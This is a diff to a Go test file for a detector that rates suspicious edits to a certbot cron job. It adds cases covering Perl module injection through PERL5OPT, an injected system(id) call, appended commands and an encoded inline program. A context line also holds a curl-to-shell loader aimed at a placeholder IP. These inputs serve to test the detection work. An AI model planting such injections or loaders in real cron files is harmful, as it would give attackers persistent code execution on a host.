@@ -2,8 +2,10 @@ package checks
 
 import (
 	"context"
+	"encoding/base64"
 	"os"
 	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -300,10 +302,10 @@ PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
 0 */12 * * * root test -x /usr/bin/certbot -a \! -d /run/systemd/system && perl -e 'sleep int(rand(43200))' && certbot -q renew --no-random-sleep-on-renew
 `
 
-// A package's random delay runs no code of its own. Anything else given to
-// perl, or added next to the delay, still keeps the change High.
+// The delay is safe only in the original job and execution environment.
 func TestRescoreSensitiveRandomDelay(t *testing.T) {
 	const delay = `perl -e 'sleep int(rand(43200))'`
+	encoded := base64.StdEncoding.EncodeToString([]byte(`perl -e 'print "another inline program"'`))
 	change := func(from, to string) string {
 		t.Helper()
 		if strings.Count(certbotCron, from) != 1 {
@@ -325,6 +327,19 @@ func TestRescoreSensitiveRandomDelay(t *testing.T) {
 		{"module", change(delay, delay+` -MEvil`), alert.High},
 		{"joined quoting", change(delay, delay+`";system(id)"`), alert.High},
 		{"environment", change(delay, `PERL5OPT=-MEvil `+delay), alert.High},
+		{"cron environment", "PERL5OPT=-MExample\n" + certbotCron, alert.High},
+		{"quoted environment", change("SHELL=", "PERL5OPT = '-MExample'\nSHELL="), alert.High},
+		{"alternate shell", change("/bin/sh", "/opt/other-shell"), alert.High},
+		{"search path", change("PATH=", "PATH=/opt/other:"), alert.High},
+		{"export before delay", change("test -x", "export PERL5OPT=-MExample && test -x"), alert.High},
+		{"quoted delay", change("&& "+delay+" &&", `&& echo "true && `+delay+` && true" &&`), alert.High},
+		{"joined lines", change("test -x", "true && \\\ntest -x"), alert.High},
+		{"extra command", change("--no-random-sleep-on-renew", "--no-random-sleep-on-renew && id"), alert.High},
+		{"extra job", certbotCron + "@daily root id\n", alert.High},
+		{"script interpreter", "#!/bin/sh\n" + certbotCron, alert.High},
+		{"other inline perl in comment", "# perl -e 'print 1'\n" + certbotCron, alert.High},
+		{"encoded perl", "# " + encoded + "\n" + certbotCron, alert.High},
+		{"comment ending in backslash", "# continued\\\n" + certbotCron, alert.High},
 		{"piped delay", change(delay+" &&", delay+" |"), alert.High},
 		{"loader instead of the command", change("certbot -q renew", "curl http://192.0.2.1/x | sh"), alert.High},
 		{"loader on a new line", certbotCron + "* * * * * root /tmp/x.sh\n", alert.High},
@@ -347,5 +362,40 @@ func TestRescoreSensitiveRandomDelay(t *testing.T) {
 				t.Errorf("without a package transaction: %v, want High", got)
 			}
 		})
+	}
+}
+
+func TestCronDelayAlertPaths(t *testing.T) {
+	log := filepath.Join(t.TempDir(), "dpkg.log")
+	if err := os.WriteFile(log, nil, 0o600); err != nil {
+		t.Fatal(err)
+	}
+	old := pkgManagerLogs
+	t.Cleanup(func() { pkgManagerLogs = old })
+	pkgManagerLogs = []string{log}
+
+	for _, tc := range []struct {
+		path, content string
+		want          alert.Severity
+	}{
+		{"/etc/cron.d/renewal", certbotCron, alert.Warning},
+		{"/etc/cron.d/certbot", "PERL5OPT=-MExample\n" + certbotCron, alert.High},
+	} {
+		t.Run(filepath.Base(tc.path), func(t *testing.T) {
+			data := []byte(tc.content)
+			live, emit := EvaluateSensitiveFileWriteSnapshot(tc.path, 0, 123, "dpkg", data, true)
+			if !emit || live.Check != "sensitive_file_modified" || live.Severity != tc.want {
+				t.Errorf("live write = %+v, emit = %t, want %v", live, emit, tc.want)
+			}
+			for _, added := range []bool{true, false} {
+				got := cronDFinding(t, cronDProvenanceHarness(t, tc.path, data, added))
+				if got.Severity != tc.want {
+					t.Errorf("cron.d added=%t: severity = %v, want %v", added, got.Severity, tc.want)
+				}
+			}
+		})
+	}
+	if !slices.Contains(MatchCrontabPatternsDeep(certbotCron, nil), "perl -e") {
+		t.Error("user crontab scan lost the inline Perl match")
 	}
 }
